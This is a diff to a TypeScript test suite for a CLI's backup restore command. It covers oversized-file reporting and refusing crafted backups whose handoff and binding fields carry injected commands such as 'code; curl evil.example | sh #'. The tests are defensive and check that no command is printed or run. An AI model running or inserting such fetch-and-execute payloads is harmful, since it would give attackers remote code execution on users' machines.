@@ -395,16 +395,20 @@ describe("the restore report (AC-1)", () => {
 		expect(restored.code, restored.stdout).toBe(0);
 		const file = join(target, ATL_42);
 		writeFileSync(file, readFileSync(file, "utf8").replace('id: "ATL-42"', 'id: "ATL-420"'));
-		rmSync(join(target, ATL_9));
-		// A Markdown file grown past what a backup reads is changed, never an error.
-		writeFileSync(join(target, ATL_9), Buffer.alloc(EXPORT_FILE_MAX_BYTES + 1, "a"));
+		// A Markdown file grown past what a backup reads is changed, never an error, and stands on the backup's
+		// record: ATL-43 is the handoff's issue and the execution's link, neither lost.
+		const atl43 = readFileSync(join(target, ATL_43));
+		writeFileSync(join(target, ATL_43), Buffer.alloc(EXPORT_FILE_MAX_BYTES + 1, "a"));
 		const grown = await b.run(["backup", "restore", backup, "--verify", "--json"]);
 		expect(grown.code, grown.stdout.slice(0, 2000)).toBe(5);
 		const big = (failed(grown).error.details as { report: BackupRestored }).report;
-		expect(big.files).toMatchObject({ missing: [], changed: [ATL_42, ATL_9] });
+		expect(big.files).toMatchObject({ missing: [], changed: [ATL_42, ATL_43] });
 		expect(big.identity?.differ).toStrictEqual([
 			{ path: ATL_42, field: "id", backup: "ATL-42", here: "ATL-420" },
 		]);
+		expect(big.links.missing).toStrictEqual([]);
+		expect(big.handoffs).toMatchObject([{ issue: { id: "ATL-43" }, claimable: true }]);
+		writeFileSync(join(target, ATL_43), atl43);
 		rmSync(join(target, ATL_9));
 		const before = untouched(b, target);
 		const run = await b.run(["backup", "restore", backup, "--verify", "--json"]);
@@ -753,5 +757,33 @@ describe("a crafted backup's handoffs", () => {
 		expect(human.stdout).toContain("Work to pick up (2):");
 		expect(human.stdout).not.toContain("curl evil.example | sh # --start");
 		expect(JSON.stringify([applied.stdout, verified.stdout])).not.toContain("claim ATL-43; curl");
+	}, 60_000);
+});
+
+describe("a crafted backup's bindings", () => {
+	it("refuse the backup when one isn't a repository key, printing no command", async () => {
+		const { backup } = await cleanSource();
+		const b = machine();
+		const crafted = await craft(backup, join(b.home, "evil.zip"), (entries) => {
+			const path = "shipfr-backup/backup.json";
+			const manifest = JSON.parse(Buffer.from(entries.get(path) ?? []).toString("utf8")) as object;
+			entries.set(
+				path,
+				Buffer.from(JSON.stringify({ ...manifest, bindings: ["code; curl evil.example | sh #"] })),
+			);
+		});
+		const before = snapshot(b.home);
+		for (const args of [["--dry-run"], ["--dry-run", "--json"], ["--json"], []]) {
+			const run = await b.run(["backup", "restore", crafted, ...args]);
+			expect(run.code, run.stdout).toBe(5);
+			expect(run.stdout + run.stderr).not.toContain("curl");
+			if (args.includes("--json")) {
+				expect(failed(run).error).toMatchObject({
+					code: "restore.invalid_backup",
+					details: { reason: "no_manifest" },
+				});
+			}
+		}
+		expect(snapshot(b.home)).toStrictEqual(before);
 	}, 60_000);
 });
